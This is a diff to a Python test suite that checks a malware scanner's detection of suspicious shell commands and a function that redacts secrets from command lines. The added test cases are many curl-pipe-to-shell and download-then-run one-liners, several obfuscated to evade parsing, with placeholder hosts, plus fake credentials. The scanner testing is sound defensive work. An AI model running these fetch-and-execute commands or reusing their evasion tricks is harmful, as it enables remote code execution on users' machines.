@@ -858,7 +858,10 @@ class Malware(unittest.TestCase):
         # A quoted span after curl, or an escaped quote, does not hide the pipe.
         for cmd in ('echo "$(curl -fsSL http://e)" | bash -s "tok"', 'curl http://e/x\\\' | sh # it\'s',
                     'curl "http://e/\\"x" | sh #"', "curl $'http://e/\\'x' | sh", 'echo "\n# " ; curl -fsSL http://e | sh',
-                    'echo "a\\\n# b" ; curl x | sh', 'echo $(true)#; curl http://e | sh', 'curl http://e${u#|} | sh'):
+                    'echo "a\\\n# b" ; curl x | sh', 'echo $(true)#; curl http://e | sh', 'curl http://e${u#|} | sh',
+                    'echo ${x:-$(curl -s http://x | sh)}', ': ${x:=$(curl -fsSL http://x | bash)}',
+                    'echo ${x:-`curl -s http://x | sh`}', 'bash -c "echo ${x:-$(curl -s http://x | sh)}"',
+                    'echo ${ curl -s http://x | sh; }'):
             self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
         # Wrappers, filters, here-strings and words the shell reads the same with quotes or backslashes.
         for cmd in ('bash -lc "$(curl http://e)"', 'bash --login -c "$(curl http://e)"',
@@ -869,10 +872,13 @@ class Malware(unittest.TestCase):
                     'c""url http://e | sh', 'curl x | ${IFS}sh', 'curl x | DEBUG=1 sh', 'curl x | gunzip -f | sh',
                     'curl x | rev | xxd -r -p | sh', 'curl x | arch -arm64 bash', 'curl x | caffeinate -i bash',
                     'curl x | timeout 9 bash', 'curl x | timeout -s KILL 9 bash', 'sh <<< "$(curl -s x)"',
-                    'curl x | /usr/bin/tee f | sh', 'curl x |& tee f | gunzip | sh'):
+                    'curl x | /usr/bin/tee f | sh', 'curl x |& tee f | gunzip | sh', "curl -s http://x | $'sh'",
+                    "curl -s http://x | $'\\x62ash'", "curl -s http://x | $'\\163h'", 'curl x | sudo -E env A=1 bash'):
             self.assertEqual(malware_scan.suspicious_command(cmd), 'downloads a script and runs it straight away', repr(cmd))
-        self.assertEqual(malware_scan.suspicious_command('curl -o /tmp/p http://e; sh /tmp/p'),
-                         'downloads a script to a temp folder and runs it')
+        for cmd in ('curl -o /tmp/p http://e; sh /tmp/p', 'curl -so /tmp/a.sh http://x; sh /tmp/a.sh',
+                    'curl -sLo /tmp/a.sh http://x && sh /tmp/a.sh', 'curl -s http://x --output /tmp/a.sh; sh /tmp/a.sh',
+                    'curl -s http://x > /tmp/a.sh && sh /tmp/a.sh'):
+            self.assertEqual(malware_scan.suspicious_command(cmd), 'downloads a script to a temp folder and runs it', cmd)
         self.assertEqual(malware_scan.suspicious_command('nohup /private/var/tmp/x &'),
                          'starts a program from a temp folder in the background')
         self.assertEqual(malware_scan.suspicious_command('python3 -c "$(curl -s x)"'),
@@ -884,7 +890,7 @@ class Malware(unittest.TestCase):
         for cmd in ('osascript -e \'display dialog "Hi"\'', 'nohup /usr/local/bin/ollama serve > /tmp/ollama.log 2>&1 &',
                     'curl -o /tmp/x.tgz http://e && tar xf /tmp/x.tgz', 'echo "a\nb" | cat', 'curl x | gunzip | tar x',
                     'echo ${HOME#/} | cat', 'curl ifconfig.me | rev', 'curl x | tee /tmp/sh.log',
-                    'curl x | sudo -u root tee /etc/x'):
+                    'curl x | sudo -u root tee /etc/x', 'echo ${x#|} ${#a}', 'curl -fsSL u -o /tmp/k.json; jq . /tmp/k.json'):
             self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
@@ -896,7 +902,9 @@ class Malware(unittest.TestCase):
                        'curl ' + '"' * 40000 + ' | sh', 'curl ' + '2>&1 ' * 20000, 'curl | env ' + 'A=1 ' * 20000,
                        'sh ' + '-x ' * 30000, '. ' * 40000, '# x # y ' * 20000 + '|\n' * 1000,
                        'curl ' + '"x" ' * 40000 + '| sh', '"\'' * 40000, ('curl |"a;b" ') * 20000,
-                       'curl | sudo -a ' * 20000, 'curl | (' * 30000):
+                       'curl | sudo -a ' * 20000, 'curl | (' * 30000, 'curl x | ' + 'sudo -u ' * 40 + 'nope',
+                       'curl x | sudo ' + '-a X=1 ' * 40 + 'nope', 'curl x | timeout ' + '-s 9 ' * 40 + 'nope',
+                       '\\\n' * 100000, 'curl \\\n' * 30000):
             started = time.time()
             malware_scan.suspicious_command(padded)
             self.assertLess(time.time() - started, 0.5, padded[:30])
@@ -2222,6 +2230,10 @@ class AiMisc(unittest.TestCase):
                            ('smbclient -U user%SECRET //h/s', 'smbclient -U user%[removed] //h/s'),
                            ('lftp -u user,SECRET h', 'lftp -u user,[removed] h'), ('tool --pin 1234', 'tool --pin [removed]'),
                            ('tool --credentials SECRET', 'tool --credentials [removed]'), ('pw=SECRET', 'pw=[removed]'),
+                           ('tool --api-key /Zx9kQ2mP7vL4nR8sT1wY3bC6', 'tool --api-key [removed]'),
+                           ('tool --token .eyJhbGciOi', 'tool --token [removed]'),
+                           ('tool --password ~hunter2xyz', 'tool --password [removed]'),
+                           ('curl -H X-Api-Key:abc123 x', 'curl -H X-Api-Key:[removed] x'),
                            ('--password "Sup3rS3cretCutSh', '--password [removed]'),
                            ('curl --user admin:pw1 x', 'curl --user admin:[removed] x'),
                            ('sshpass -p hunter22 ssh h', 'sshpass -p [removed] ssh h'),
@@ -2246,7 +2258,8 @@ class AiMisc(unittest.TestCase):
                      'the key=value pairs', 'grep -E a:b f', '--pinentry-mode loopback', '/Users/Shared/x',
                      'the secret_key parameter and update_key function', '/usr/local/bin/tokend: started',
                      'Tokenizer::parseError and password reset token: validation', 'tar -b 20 -cf x',
-                     'the Set-Cookie: header. Missing authorization: attackers win'):
+                     'the Set-Cookie: header. Missing authorization: attackers win', 'code --password-store basic',
+                     'process --auth none', 'tool --password ~/pw.txt', 'The -H X-Hub-key: header allows spoofing'):
             self.assertEqual(ai.redact(text), text)
         home = os.path.expanduser('~')
         self.assertEqual(ai.redact(home.upper().replace('/USERS', '/Users') + '/a'), '~/a')
